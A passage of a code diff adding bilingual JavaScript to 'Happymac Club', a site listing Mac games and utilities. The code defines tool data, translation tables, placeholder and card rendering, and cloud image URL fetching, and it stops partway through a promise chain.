+                subtitle: "键盘，鼠标，触控板，样样高效，脱胎换骨，在此一举。",
+                detailUrl: "https://www.better365.cn/bab2.html",
+                downloadUrl: "https://wwjn.lanzout.com/i6L3e2r63fva",
+                previewSrc: "https://13315641.s21i.faiusr.com/4/1/ABUIABAEGAAgr9Ck_AUopr7t7AEwsBE4sgw.png"
+            },
+            {
+                name: "自动切换输入法",
+                image: "https://13315641.s21i.faiusr.com/4/1/ABUIABAEGAAg7caMgQYoqIf1wQQwgAg4gAg.png.webp",
+                description: "释放双手，畅快输入。自动识别并切换中英文输入法，节省大量手动切换时间，提升输入效率。",
+                subtitle: "释放双手，畅快输入",
+                detailUrl: "https://www.better365.cn/AutoSwitchInput.html",
+                downloadUrl: "https://apps.apple.com/cn/app/%E8%87%AA%E5%8A%A8%E5%88%87%E6%8D%A2%E8%BE%93%E5%85%A5%E6%B3%95/id1470350547?mt=12",
+                previewSrc: "https://13315641.s21i.faiusr.com/2/1/ABUIABACGAAgq_KfgQYot_KFpQcw3xU47ww.jpg"
+            },
+            {
+                name: "键指如飞",
+                image: "https://13315641.s21i.faiusr.com/4/1/ABUIABAEGAAg8d-nhgYo5M6q_AIwgAQ4gAQ.png",
+                description: "双击Command，集中展示当前App快捷键，助你迅速掌握App快捷键。让你的操作更加流畅高效。",
+                subtitle: "快捷键，一览无余。",
+                detailUrl: "https://www.better365.cn/FlyKey.html",
+                downloadUrl: "https://wwzl.lanzouw.com/iXc7G2idfsli",
+                previewSrc: "https://13315641.s21i.faiusr.com/2/1/ABUIABACGAAg8-iigQYo1fO3vQMwwBY4hQ0.jpg"
+            }
+        ];
+        
+        // 创建占位符的函数
+        function createPlaceholders() {
+            // 获取列表容器
+            const gameListElement = document.getElementById('gameList');
+            const smallGameListElement = document.getElementById('smallGameList');
+            const toolListElement = document.getElementById('toolList');
+            
+            // 清空现有内容
+            gameListElement.innerHTML = '';
+            smallGameListElement.innerHTML = '';
+            toolListElement.innerHTML = '';
+            
+            // 为游戏创建占位符
+            for (let i = 0; i < gamesData.length; i++) {
+                const widthValues = [60, 70, 65, 55, 75, 85, 90]; // 不同的宽度值
+                const placeholderCard = document.createElement('div');
+                placeholderCard.className = 'card-placeholder';
+                
+                // 设置占位符内容，使用随机宽度值使占位符看起来更自然
+                placeholderCard.innerHTML = `
+                    <div class="image-placeholder"></div>
+                    <div class="text-placeholder" style="width: ${widthValues[i % widthValues.length]}%;"></div>
+                    <div class="text-placeholder" style="width: ${widthValues[(i + 2) % widthValues.length]}%;"></div>
+                    <div class="text-placeholder" style="width: ${widthValues[(i + 4) % widthValues.length]}%;"></div>
+                    <div class="button-placeholder"></div>
+                `;
+                
+                gameListElement.appendChild(placeholderCard);
+            }
+
+      // 为小游戏创建占位符
+      for (let i = 0; i < smallGamesData.length; i++) {
+        const widthValues = [60, 70, 65, 55, 75, 85, 90]; // 不同的宽度值
+        const placeholderCard = document.createElement('div');
+        placeholderCard.className = 'card-placeholder';
+
+        // 设置占位符内容
+        placeholderCard.innerHTML = `
+                    <div class="image-placeholder"></div>
+                    <div class="text-placeholder" style="width: ${widthValues[i % widthValues.length]}%;"></div>
+                    <div class="text-placeholder" style="width: ${widthValues[(i + 2) % widthValues.length]}%;"></div>
+                    <div class="text-placeholder" style="width: ${widthValues[(i + 4) % widthValues.length]}%;"></div>
+                    <div class="button-placeholder"></div>
+                `;
+
+        smallGameListElement.appendChild(placeholderCard);
+            }
+            
+            // 为工具创建占位符
+            for (let i = 0; i < toolsData.length; i++) {
+                const widthValues = [60, 70, 65, 55, 75, 85, 90]; // 不同的宽度值
+                const placeholderCard = document.createElement('div');
+                placeholderCard.className = 'card-placeholder';
+                
+                // 设置占位符内容
+                placeholderCard.innerHTML = `
+                    <div class="image-placeholder"></div>
+                    <div class="text-placeholder" style="width: ${widthValues[i % widthValues.length]}%;"></div>
+                    <div class="text-placeholder" style="width: ${widthValues[(i + 2) % widthValues.length]}%;"></div>
+                    <div class="text-placeholder" style="width: ${widthValues[(i + 4) % widthValues.length]}%;"></div>
+                    <div class="button-placeholder"></div>
+                `;
+                
+                toolListElement.appendChild(placeholderCard);
+            }
+        }
+        
+        // 页面加载时立即创建占位符
+    document.addEventListener('DOMContentLoaded', function () {
+            // 创建占位符
+            createPlaceholders();
+        });
+        
+        // 获取游戏列表容器
+        const gameListElement = document.getElementById('gameList');
+        
+        // 初始化云开发
+        const app = new cloud.Cloud({
+            identityless: true,
+            resourceAppid: 'wx93739e7f65cff363',
+            resourceEnv: cloudEnvId
+        });
+
+
+    // 获取工具列表容器
+    const toolListElement = document.getElementById('toolList');
+
+    // 翻译配置
+    const translations = {
+      'zh': {
+        // 导航
+        'nav.home': '首页',
+        'nav.games': '游戏专区',
+        'nav.tools': '工具下载',
+        'nav.about': '关于我们',
+
+        // 标题
+        'title.hero': 'Happymac Club',
+        'subtitle.hero': '完全免费，致力于更好更丰富的mac生态',
+        'title.games': '热门游戏',
+        'title.smallgames': '精品小游戏',
+        'title.tools': '实用工具',
+
+        // 按钮
+        'btn.tutorial': '安装教程',
+        'btn.start': '立即开始',
+        'btn.details': '查看详情',
+
+        // 页脚
+        'footer.privacy': '隐私政策',
+        'footer.contact': '联系我们',
+        'footer.copyright': '© 2025 Happymac Club 版权所有',
+
+        // 游戏和工具描述将在数据中定义
+      },
+      'en': {
+        // 导航
+        'nav.home': 'Home',
+        'nav.games': 'Games',
+        'nav.tools': 'Tools',
+        'nav.about': 'About Us',
+
+        // 标题
+        'title.hero': 'Happymac Club',
+        'subtitle.hero': 'Completely free, dedicated to a better and richer Mac ecosystem',
+        'title.games': 'Popular Games',
+        'title.smallgames': 'Featured Mini Games',
+        'title.tools': 'Useful Tools',
+
+        // 按钮
+        'btn.tutorial': 'Installation Guide',
+        'btn.start': 'Start Now',
+        'btn.details': 'View Details',
+
+        // 页脚
+        'footer.privacy': 'Privacy Policy',
+        'footer.contact': 'Contact Us',
+        'footer.copyright': '© 2025 Happymac Club All Rights Reserved',
+      }
+    };
+
+    // 游戏和工具描述的翻译
+    const contentTranslations = {
+      'zh': {
+        // 热门游戏
+        'game.jcc.name': '金铲铲之战',
+        'game.jcc.description': '腾讯精品策略对战游戏，基于LOL英雄联盟宇宙的自走棋手游。全新英雄、羁绊和装备，体验多样策略玩法。',
+        'game.wwqy.name': '无畏契约',
+        'game.wwqy.description': '通过Start云游戏，在Mac上畅玩无畏契约。支持Intel和M系列芯片，让你的Mac秒变游戏主机。',
+        'game.ys.name': '原神',
+        'game.ys.description': '米哈游开发的开放世界冒险RPG游戏，通过PlayCover在Mac上畅玩iOS版原神，探索奇幻的提瓦特大陆。',
+        'game.lkwg.name': '洛克王国',
+        'game.lkwg.description': '经典的宠物养成与对战网页游戏，通过360极速浏览器在Mac上重温儿时回忆。',
+        'game.xlgwy.name': '星露谷物语',
+        'game.xlgwy.description': '由Eric Barone独立开发的农场模拟RPG游戏，在Mac上享受种植、养殖、挖矿、钓鱼和社交的乡村生活。',
+        'game.zwdzjs.name': '植物大战僵尸',
+        'game.zwdzjs.description': '经典塔防游戏，通过各种植物抵御成群的僵尸入侵，操作简单上手快，让您在Mac上轻松享受战略防御的乐趣。',
+        'game.hsjj.name': '红色警戒',
+        'game.hsjj.description': '经典即时战略游戏，玩家可以指挥部队进行战斗，建立基地，收集资源，研发科技，体验紧张刺激的战争策略。',
+        'game.4399.name': '4399游戏平台',
+        'game.4399.description': '中国最大的小游戏平台之一，通过360极速浏览器在Mac上畅玩数千款Flash小游戏，重温经典游戏体验。',
+        'game.crossover.name': 'CrossOver',
+        'game.crossover.description': '在Mac上运行Windows软件和游戏的终极解决方案，无需安装虚拟机或双系统，轻松畅玩Windows游戏。',
+
+        // 精品小游戏
+        'smallgame.sgrz.name': '水果忍者(体感版)',
+        'smallgame.sgrz.description': '经典的水果切割游戏体感版，使用Mac摄像头追踪手部动作，挥动手臂切割屏幕上的水果，体验独特的互动乐趣。',
+
+        // 工具部分 (示例几个)
+        // 工具部分完整翻译
+        'tool.battery.name': 'Battery',
+        'tool.battery.description': 'Mac电池健康管理工具，可实时监测电池状态并控制充电上限。支持设定充放电区间、电量预警、温度监控与热保护功能，全方位延长电池寿命。提供丰富的电池参数监测，包括健康度、容量、循环次数等。',
+        'tool.battery.subtitle': '电池充电健康管理专家',
+
+        'tool.ifan.name': 'iFan',
+        'tool.ifan.description': '可以使你控制Mac电脑的风扇转速，支持设置最大转速和手动调整单个风扇转速。原生支持Apple M系列和Intel芯片。',
+        'tool.ifan.subtitle': '强劲风力，由你控制！',
+
+        'tool.xapp.name': 'XApp',
+        'tool.xapp.description': '帮你找到应用程序的缓存、配置等文件，一键卸载，干净、零残留，清理Mac的好帮手。原生支持Apple M系列和Intel芯片。',
+        'tool.xapp.subtitle': '一键拖拽卸载App，干净无残留！',
+
+        'tool.state.name': 'State',
+        'tool.state.description': '功能强大、实用的Mac电脑运行状态管理应用，实时监测显示CPU、内存、硬盘、温度、风扇、网络信息以及开机时间等信息。',
+        'tool.state.subtitle': '优秀的Mac硬件运行状态监测工具',
+
+        'tool.ibar.name': 'iBar',
+        'tool.ibar.description': '可进行自定义隐藏及显示菜单栏图标，让菜单栏瞬间清爽整洁！支持将菜单栏图标隐藏后在聚合浮窗显示。',
+        'tool.ibar.subtitle': '隐藏菜单栏图标，瞬间清爽！',
+
+        'tool.icopy.name': 'iCopy',
+        'tool.icopy.description': '将剪切板、快捷回复两大专注提升效率功能合一，效率倍增神器。减少90%重复输入工作，效率提升达到新高度！',
+        'tool.icopy.subtitle': '剪切板、快捷回复强强组合，无与伦比的效率倍增神器！',
+
+        'tool.fastzip.name': 'FastZip',
+        'tool.fastzip.description': '拥有压缩、解压、预览、加密压缩、分卷压缩、固实压缩等超多功能，配备多线程压缩利器，辅以右键压缩解压便捷。',
+        'tool.fastzip.subtitle': '压缩、解压、预览，样样好用！',
+
+        'tool.超级右键.name': '超级右键',
+        'tool.超级右键.description': '强大的Mac右键菜单工具，新建文件、常用目录、发送/复制文件、自定义文件夹图标、拷贝路径、隐藏/显示文件等功能。',
+        'tool.超级右键.subtitle': '专业，更有实力。',
+
+        'tool.ishot.name': 'iShot',
+        'tool.ishot.description': 'Mac截图/长截图/全屏带壳截图/贴图/标注/取色/录屏/录音/OCR/翻译，十合一工具，一个顶十个，样样皆优秀！',
+        'tool.ishot.subtitle': '一个顶十个，样样皆优秀！',
+
+        'tool.better and better.name': 'Better And Better',
+        'tool.better and better.description': '全面提升Mac触控板、鼠标、键盘使用，数百种动作手势、绘图手势与预设、脚本、快捷键完美协作，带来无与伦比的操作体验。',
+        'tool.better and better.subtitle': '键盘，鼠标，触控板，样样高效，脱胎换骨，在此一举。',
+
+        'tool.自动切换输入法.name': '自动切换输入法',
+        'tool.自动切换输入法.description': '释放双手，畅快输入。自动识别并切换中英文输入法，节省大量手动切换时间，提升输入效率。',
+        'tool.自动切换输入法.subtitle': '释放双手，畅快输入',
+
+        'tool.键指如飞.name': '键指如飞',
+        'tool.键指如飞.description': '双击Command，集中展示当前App快捷键，助你迅速掌握App快捷键。让你的操作更加流畅高效。',
+        'tool.键指如飞.subtitle': '快捷键，一览无余。',
+        // ... 其他工具的翻译
+      },
+      'en': {
+        // 热门游戏
+        'game.jcc.name': 'Teamfight Tactics',
+        'game.jcc.description': 'Tencent\'s premium strategy game based on the League of Legends universe. Experience diverse strategic gameplay with new heroes, bonds, and equipment.',
+        'game.wwqy.name': 'Valorant',
+        'game.wwqy.description': 'Play Valorant on Mac through Start cloud gaming. Supports both Intel and M series chips, turning your Mac into a gaming console instantly.',
+        'game.ys.name': 'Genshin Impact',
+        'game.ys.description': 'An open-world adventure RPG developed by miHoYo. Play the iOS version on Mac through PlayCover and explore the fantasy world of Teyvat.',
+        'game.lkwg.name': 'Roco Kingdom',
+        'game.lkwg.description': 'Classic pet raising and battle web game. Relive childhood memories on Mac through 360 Speed Browser.',
+        'game.xlgwy.name': 'Stardew Valley',
+        'game.xlgwy.description': 'A farming simulation RPG independently developed by Eric Barone. Enjoy planting, breeding, mining, fishing, and socializing in rural life on Mac.',
+        'game.zwdzjs.name': 'Plants vs. Zombies',
+        'game.zwdzjs.description': 'Classic tower defense game where you use various plants to resist zombie invasions. Simple operation and quick to learn, enjoy strategic defense fun on Mac.',
+        'game.hsjj.name': 'Red Alert',
+        'game.hsjj.description': 'Classic real-time strategy game where players command troops in battle, establish bases, collect resources, and develop technologies for an intense war strategy experience.',
+        'game.4399.name': '4399 Game Platform',
+        'game.4399.description': 'One of China\'s largest mini-game platforms. Play thousands of Flash games on Mac through 360 Speed Browser, reliving classic gaming experiences.',
+        'game.crossover.name': 'CrossOver',
+        'game.crossover.description': 'The ultimate solution for running Windows software and games on Mac without installing virtual machines or dual systems. Easily play Windows games.',
+
+        // 精品小游戏
+        'smallgame.sgrz.name': 'Fruit Ninja (Motion Sensing)',
+        'smallgame.sgrz.description': 'Classic fruit-cutting game with motion sensing. Use Mac\'s camera to track hand movements and slice fruits on screen by waving your arms, experiencing unique interactive fun.',
+
+        // 工具部分 (示例几个)
+        'tool.battery.name': 'Battery',
+        'tool.battery.description': 'Mac battery health management tool that monitors battery status in real-time and controls charging limits. Supports setting charging intervals, low battery alerts, temperature monitoring, and thermal protection to extend battery life. Provides rich battery parameter monitoring including health, capacity, and cycle count.',
+        'tool.battery.subtitle': 'Battery Charging Health Management Expert',
+
+        'tool.ifan.name': 'iFan',
+        'tool.ifan.description': 'Control your Mac\'s fan speed with customizable settings for maximum speed and individual fan adjustments. Native support for Apple M series and Intel chips.',
+        'tool.ifan.subtitle': 'Powerful Cooling, Under Your Control!',
+
+        'tool.xapp.name': 'XApp',
+        'tool.xapp.description': 'Finds application cache, configuration, and other files for one-click uninstallation with zero residue. A great helper for cleaning your Mac. Native support for Apple M series and Intel chips.',
+        'tool.xapp.subtitle': 'Drag and Drop App Uninstaller, Clean and Residue-Free!',
+
+        'tool.state.name': 'State',
+        'tool.state.description': 'Powerful and practical Mac status management application that monitors and displays real-time information about CPU, memory, disk, temperature, fans, network, and boot time.',
+        'tool.state.subtitle': 'Excellent Mac Hardware Status Monitoring Tool',
+
+        'tool.ibar.name': 'iBar',
+        'tool.ibar.description': 'Customize, hide, and show menu bar icons for a clean and tidy menu bar! Supports displaying hidden menu bar icons in a floating window.',
+        'tool.ibar.subtitle': 'Hide Menu Bar Icons, Instantly Clean!',
+
+        'tool.icopy.name': 'iCopy',
+        'tool.icopy.description': 'Combines clipboard management and quick reply functions in one efficiency-boosting tool. Reduces repetitive input work by 90%, taking your productivity to new heights!',
+        'tool.icopy.subtitle': 'Clipboard & Quick Reply Combined, Unparalleled Efficiency Booster!',
+
+        'tool.fastzip.name': 'FastZip',
+        'tool.fastzip.description': 'Features compression, extraction, preview, encrypted compression, volume splitting, solid compression, and more. Equipped with multi-threaded compression and convenient right-click compression/extraction.',
+        'tool.fastzip.subtitle': 'Compression, Extraction, Preview - Excellence in Everything!',
+
+        'tool.超级右键.name': 'Super Right Click',
+        'tool.超级右键.description': 'Powerful Mac right-click menu tool with features for creating new files, accessing common directories, sending/copying files, customizing folder icons, copying paths, and hiding/showing files.',
+        'tool.超级右键.subtitle': 'Professional, More Powerful.',
+
+        'tool.ishot.name': 'iShot',
+        'tool.ishot.description': 'Mac screenshot/scrolling screenshot/full-screen device frame screenshot/sticky note/annotation/color picker/screen recording/audio recording/OCR/translation, ten tools in one, each excellent!',
+        'tool.ishot.subtitle': 'Ten Tools in One, Excellence in All!',
+
+        'tool.better and better.name': 'Better And Better',
+        'tool.better and better.description': 'Comprehensively enhances Mac touchpad, mouse, and keyboard usage with hundreds of action gestures, drawing gestures, presets, scripts, and shortcuts working in perfect harmony for an unparalleled operating experience.',
+        'tool.better and better.subtitle': 'Keyboard, Mouse, Touchpad - Efficient, Transformed, All at Once.',
+
+        'tool.自动切换输入法.name': 'Auto Input Switcher',
+        'tool.自动切换输入法.description': 'Free your hands for smooth typing. Automatically recognizes and switches between Chinese and English input methods, saving manual switching time and improving input efficiency.',
+        'tool.自动切换输入法.subtitle': 'Free Your Hands, Type Smoothly',
+
+        'tool.键指如飞.name': 'FlyKey',
+        'tool.键指如飞.description': 'Double-click Command to display the current app\'s shortcuts, helping you quickly master app shortcuts and making your operations smoother and more efficient.',
+        'tool.键指如飞.subtitle': 'Shortcuts at a Glance.',
+        // ... 其他工具的翻译
+      }
+    };
+
+    // 当前语言
+    let currentLang = 'zh';
+
+    // 翻译函数
+    function t(key) {
+      // 先检查内容翻译
+      if (contentTranslations[currentLang] && contentTranslations[currentLang][key]) {
+        return contentTranslations[currentLang][key];
+      }
+      // 再检查常规翻译
+      if (translations[currentLang] && translations[currentLang][key]) {
+        return translations[currentLang][key];
+      }
+      // 找不到翻译则返回键名
+      return key;
+    }
+
+    // 更新页面上的所有带有data-i18n属性的元素
+    function updatePageTexts() {
+      const elements = document.querySelectorAll('[data-i18n]');
+      elements.forEach(el => {
+        const key = el.getAttribute('data-i18n');
+        if (translations[currentLang] && translations[currentLang][key]) {
+          el.textContent = translations[currentLang][key];
+        }
+      });
+      
+      // 更新标题
+      document.querySelector('.hero-title').textContent = t('title.hero');
+      document.querySelector('.hero-title + div p').textContent = t('subtitle.hero');
+
+      // 更新各部分标题
+      document.querySelector('h2#games').textContent = t('title.games');
+      document.querySelector('h2#smallgames').textContent = t('title.smallgames');
+      document.querySelector('h2#tools').textContent = t('title.tools');
+
+      // 更新页脚文本
+      document.querySelector('.footer-link[href="privacy.html"]').textContent = t('footer.privacy');
+      document.querySelector('.footer-link[href="mailto:2790751195@qq.com"]').textContent = t('footer.contact');
+      document.querySelector('.footer-copyright').innerHTML = t('footer.copyright') + '<br>' +
+        '粤ICP备2025383168号';
+
+      // 高亮当前语言按钮
+      document.querySelectorAll('.lang-btn').forEach(btn => {
+        if (btn.getAttribute('data-lang') === (currentLang === 'zh' ? 'zh-CN' : 'en')) {
+          btn.classList.add('active');
+        } else {
+          btn.classList.remove('active');
+        }
+      });
+    }
+
+    // 切换语言
+    function switchLanguage(lang) {
+      currentLang = lang;
+
+      // 更新页面文本
+      updatePageTexts();
+
+      // 重新创建游戏和工具卡片
+      createGameCards();
+      createSmallGameCards();
+      createToolCards();
+
+      // 保存用户语言偏好
+      localStorage.setItem('preferred_language', lang);
+      
+      // 添加这段代码来更新语言按钮状态
+      document.querySelectorAll('.lang-btn').forEach(btn => {
+        if (btn.getAttribute('data-lang') === lang) {
+          btn.classList.add('active');
+        } else {
+          btn.classList.remove('active');
+        }
+      });
+    }
+    // 获取浏览器语言
+    function getBrowserLanguage() {
+      const language = navigator.language || navigator.userLanguage;
+      return language.split('-')[0]; // 提取主要语言代码，如'zh-CN'变为'zh'
+    }
+
+    // 初始化语言
+    function initLanguage() {
+      // 首先检查是否有保存的语言偏好
+      const savedLang = localStorage.getItem('preferred_language');
+      if (savedLang && ['zh', 'en'].includes(savedLang)) {
+        currentLang = savedLang;
+      } else {
+        // 否则使用浏览器语言，如果浏览器语言不支持则默认使用中文
+        const browserLang = getBrowserLanguage();
+        currentLang = ['zh', 'en'].includes(browserLang) ? browserLang : 'zh';
+      }
+
+      // 更新页面文本
+      updatePageTexts();
+
+      // 添加data-i18n属性到HTML元素
+      addI18nAttributes();
+      
+      // 添加这段代码来更新语言按钮状态
+      document.querySelectorAll('.lang-btn').forEach(btn => {
+        if (btn.getAttribute('data-lang') === currentLang) {
+          btn.classList.add('active');
+        } else {
+          btn.classList.remove('active');
+        }
+      });
+    }
+    // 在页面加载完成后添加data-i18n属性
+    function addI18nAttributes() {
+      // 为导航栏添加属性
+      const navItems = {
+        '首页': 'nav.home',
+        '游戏专区': 'nav.games',
+        '工具下载': 'nav.tools',
+        '关于我们': 'nav.about'
+      };
+
+      document.querySelectorAll('.nav-link').forEach(link => {
+        const text = link.textContent.trim();
+        if (navItems[text] && !link.hasAttribute('data-i18n')) {
+          link.setAttribute('data-i18n', navItems[text]);
+        }
+      });
+
+      // 修改游戏和工具卡片创建函数，使用翻译键
+      // 这部分会在创建卡片的函数中实现
+    }
+
+    // 修改createGameCards函数使用翻译
+        function createGameCards() {
+            // 清空游戏列表中的占位符
+            gameListElement.innerHTML = '';
+            
+            gamesData.forEach(game => {
+                // 创建游戏卡片元素
+                const gameCard = document.createElement('div');
+                gameCard.className = 'card';
+                
+        // 判断是否为CloudID图片
+                const isCloudImage = !game.image || game.image.includes('cloud1-0gys80m48da147a1');
+
+        // 获取游戏名称和描述的翻译键
+        const nameKey = `game.${game.guideUrl.replace('games/', '').replace('.html', '')}.name`;
+        const descKey = `game.${game.guideUrl.replace('games/', '').replace('.html', '')}.description`;
+                
+                // 设置卡片内容
+                if (isCloudImage) {
+                    gameCard.innerHTML = `
+                        <div class="image">
+                            <div class="cloud-image-loading" style="width: 100%; height: 100%; display: flex; align-items: center; justify-content: center; background-color: #f0f0f0; border-radius: 8px;">
+                                <div style="width: 24px; height: 24px; border: 2px solid rgba(0,0,0,0.1); border-top-color: #2196F3; border-radius: 50%; animation: spin 1s linear infinite;"></div>
+                            </div>
+                    <img src="${game.image || ''}" alt="${t(nameKey)}" style="display: none;"
+                                onload="if(this.src !=''){this.style.display='block'; this.previousElementSibling.style.display='none';}"
+                                onerror="this.src=''; this.style.display='block'; this.previousElementSibling.style.display='none';">
+                        </div>
+                        <div class="info">
+                            <div class="info-content">
+                    <div class="title">${t(nameKey)}</div>
+                    <div class="description">${t(descKey)}</div>
+                            </div>
+                    <a href="${game.guideUrl}" class="guide-btn">${t('btn.tutorial')}</a>
+                        </div>
+                    `;
+                } else {
+                gameCard.innerHTML = `
+                    <div class="image">
+                    <img src="${game.image}" alt="${t(nameKey)}" onerror="this.src=''">
+                    </div>
+                    <div class="info">
+                            <div class="info-content">
+                    <div class="title">${t(nameKey)}</div>
+                    <div class="description">${t(descKey)}</div>
+                            </div>
+                    <a href="${game.guideUrl}" class="guide-btn">${t('btn.tutorial')}</a>
+                    </div>
+                `;
+                }
+                
+                // 将卡片添加到游戏列表中
+                gameListElement.appendChild(gameCard);
+            });
+        }
+        
+    // 修改createSmallGameCards函数使用翻译
+    function createSmallGameCards() {
+      // 清空小游戏列表中的占位符
+      smallGameListElement.innerHTML = '';
+
+      smallGamesData.forEach(game => {
+        // 创建小游戏卡片元素
+        const gameCard = document.createElement('div');
+        gameCard.className = 'card';
+
+        // 获取小游戏名称和描述的翻译键
+        const nameKey = `smallgame.${game.guideUrl.replace('smallgames/', '').replace('.html', '')}.name`;
+        const descKey = `smallgame.${game.guideUrl.replace('smallgames/', '').replace('.html', '')}.description`;
+
+        // 设置卡片内容
+        gameCard.innerHTML = `
+            <div class="image">
+                <img src="${game.image}" alt="${t(nameKey)}" onerror="this.src=''">
+            </div>
+            <div class="info">
+                <div class="info-content">
+                    <div class="title">${t(nameKey)}</div>
+                    <div class="description">${t(descKey)}</div>
+                </div>
+                <a href="${game.guideUrl}" class="guide-btn">${t('btn.start')}</a>
+            </div>
+        `;
+
+        // 将卡片添加到小游戏列表中
+        smallGameListElement.appendChild(gameCard);
+      });
+    }
+
+    // 修改createToolCards函数使用翻译
+        function createToolCards() {
+            // 清空工具列表中的占位符
+            toolListElement.innerHTML = '';
+            
+            toolsData.forEach(tool => {
+                // 创建工具卡片元素
+                const toolCard = document.createElement('div');
+                toolCard.className = 'card';
+
+        // 获取工具名称和描述的翻译键
+        const nameKey = `tool.${tool.name.toLowerCase()}.name`;
+        const descKey = `tool.${tool.name.toLowerCase()}.description`;
+        const subtitleKey = `tool.${tool.name.toLowerCase()}.subtitle`;
+                
+                // 设置卡片内容
+                toolCard.innerHTML = `
+                    <div class="image">
+                <img src="${tool.image}" alt="${t(nameKey)}">
+                    </div>
+                    <div class="info">
+                        <div class="info-content">
+                <div class="title">${t(nameKey)}</div>
+                    ${tool.subtitle ? `<div class="subtitle">${t(subtitleKey)}</div>` : ''}
+                <div class="description">${t(descKey)}</div>
+                        </div>
+                <a href="tool.html?detail=${encodeURIComponent(tool.detailUrl)}
+                &download=${encodeURIComponent(tool.downloadUrl)}
+                &name=${encodeURIComponent(t(nameKey))}
+                &name_zh=${encodeURIComponent(contentTranslations['zh'][nameKey])}
+                &name_en=${encodeURIComponent(contentTranslations['en'][nameKey])}
+                &subtitle=${encodeURIComponent(t(subtitleKey))}
+                &subtitle_zh=${encodeURIComponent(contentTranslations['zh'][subtitleKey])}
+                &subtitle_en=${encodeURIComponent(contentTranslations['en'][subtitleKey])}
+                &desc=${encodeURIComponent(t(descKey))}
+                &desc_zh=${encodeURIComponent(contentTranslations['zh'][descKey])}
+                &desc_en=${encodeURIComponent(contentTranslations['en'][descKey])}
+                &image=${encodeURIComponent(tool.image)}
+                &preview=${encodeURIComponent(tool.previewSrc)}" 
+                class="download-btn">${t('btn.details')}</a>
+                    </div>
+                `;
+                
+                // 将卡片添加到工具列表中
+                toolListElement.appendChild(toolCard);
+            });
+        }
+
+    // 页面加载完成后初始化语言
+    document.addEventListener('DOMContentLoaded', function () {
+      // 初始化已有的功能
+      const existingInit = window.onload || function () { };
+
+      // 添加语言初始化
+      window.onload = function () {
+        existingInit();
+        initLanguage();
+      };
+    });
+        // 初始化云开发并创建卡片
+        app.init().then(() => {
+            // 收集所有需要获取临时URL的文件ID
+            const fileIdList = [];
+            
+            // 添加游戏图片
+            if (lkwgImageFileId && lkwgImageFileId.startsWith('cloud://')) {
+                fileIdList.push(lkwgImageFileId);
+            }
+            
+            // 添加CrossOver图片
+            const crossoverLogoFileId = 'cloud://cloud1-0gys80m48da147a1.636c-cloud1-0gys80m48da147a1-1304271127/staticPages/games/crossover/crossover-logo.png';
+            if (crossoverLogoFileId) {
+                fileIdList.push(crossoverLogoFileId);
+            }
+            
+            // 添加红色警戒图片
+            if (hsjjLogoFileId) {
+                fileIdList.push(hsjjLogoFileId);
+            }
+            
+            // 添加星露谷物语图片
+            if (xlgwyLogoFileId) {
+                fileIdList.push(xlgwyLogoFileId);
+            }
+            
+            // 添加植物大战僵尸图片
+            if (zwdzjsLogoFileId) {
+                fileIdList.push(zwdzjsLogoFileId);
+            }
+            
+            if (fileIdList.length === 0) {
+        // 如果没有云存储路径，先初始化语言再创建卡片
+        initLanguage();
+                createGameCards();
+        createSmallGameCards();
+                createToolCards();
+                return;
+            }
+            
+            // 获取所有临时URL
+            return app.getTempFileURL({
+                fileList: fileIdList
+            }).then(res => {
+                if (res.fileList && res.fileList.length > 0) {
+                    // 更新洛克王国游戏图片
+                    if (lkwgImageFileId && lkwgImageFileId.startsWith('cloud://')) {
+                        const lkwgResult = res.fileList.find(item => item.fileID === lkwgImageFileId);
+                        if (lkwgResult && lkwgResult.tempFileURL) {
+                            // 找到对应的DOM元素并更新
+                            const lkwgImages = document.querySelectorAll(`.card img[alt="洛克王国"]`);
+                            lkwgImages.forEach(img => {
+                                if (img.style.display === 'none') {
+                                    img.src = lkwgResult.tempFileURL;
+                                }
+                            });
+                            gamesData[3].image = lkwgResult.tempFileURL;
+                        }
+                    }
+                    
+                    // 更新CrossOver游戏图片
+                    if (crossoverLogoFileId && gamesData[8]) {
+                        const crossoverResult = res.fileList.find(item => item.fileID === crossoverLogoFileId);
+                        if (crossoverResult && crossoverResult.tempFileURL) {
+                            // 找到对应的DOM元素并更新
+                            const crossoverImages = document.querySelectorAll(`.card img[alt="CrossOver"]`);
+                            crossoverImages.forEach(img => {
+                                if (img.style.display === 'none') {
+                                    img.src = crossoverResult.tempFileURL;
+                                }
+                            });
+                            gamesData[8].image = crossoverResult.tempFileURL;
+                        }
+                    }
+                    
+                    // 更新红色警戒游戏图片
+                    if (hsjjLogoFileId) {
+                        const hsjjResult = res.fileList.find(item => item.fileID === hsjjLogoFileId);
+                        if (hsjjResult && hsjjResult.tempFileURL) {
+                            // 找到对应的DOM元素并更新
+                            const hsjjImages = document.querySelectorAll(`.card img[alt="红色警戒"]`);
+                            hsjjImages.forEach(img => {
+                                if (img.style.display === 'none') {
+                                    img.src = hsjjResult.tempFileURL;
+                                }
+                            });
+                            gamesData[6].image = hsjjResult.tempFileURL;
+                        }
+                    }
+                    
+                    // 更新星露谷物语游戏图片
+                    if (xlgwyLogoFileId) {
+                        const xlgwyResult = res.fileList.find(item => item.fileID === xlgwyLogoFileId);
+                        if (xlgwyResult && xlgwyResult.tempFileURL) {
+                            // 找到对应的DOM元素并更新
+                            const xlgwyImages = document.querySelectorAll(`.card img[alt="星露谷物语"]`);
+                            xlgwyImages.forEach(img => {
+                                if (img.style.display === 'none') {
+                                    img.src = xlgwyResult.tempFileURL;
+                                }
+                            });
+                            gamesData[4].image = xlgwyResult.tempFileURL;
+                        }
+                    }
+                    
+                    // 更新植物大战僵尸游戏图片
+                    if (zwdzjsLogoFileId) {
+                        const zwdzjsResult = res.fileList.find(item => item.fileID === zwdzjsLogoFileId);
+                        if (zwdzjsResult && zwdzjsResult.tempFileURL) {
+                            // 找到对应的DOM元素并更新
+                            const zwdzjsImages = document.querySelectorAll(`.card img[alt="植物大战僵尸"]`);
+                            zwdzjsImages.forEach(img => {
+                                if (img.style.display === 'none') {
+                                    img.src = zwdzjsResult.tempFileURL;
+                                }
+                            });
+                            gamesData[5].image = zwdzjsResult.tempFileURL;
+                        }
+                    }
+                    
+                    // 更新工具预览图URL
+                    toolsData.forEach(tool => {
+                        if (tool._previewIndex !== undefined) {
+                            const fileResult = res.fileList[tool._previewIndex];
+                            if (fileResult && fileResult.tempFileURL) {
+                                tool.previewSrc = fileResult.tempFileURL;
+                            }
+                            delete tool._previewIndex; // 清理临时属性
+                        }
+                    });
+                }
+                
+        // 先初始化语言，再创建卡片
+        initLanguage();
+            createGameCards();
+        createSmallGameCards();
+            createToolCards();
+            });
+        }).catch(err => {
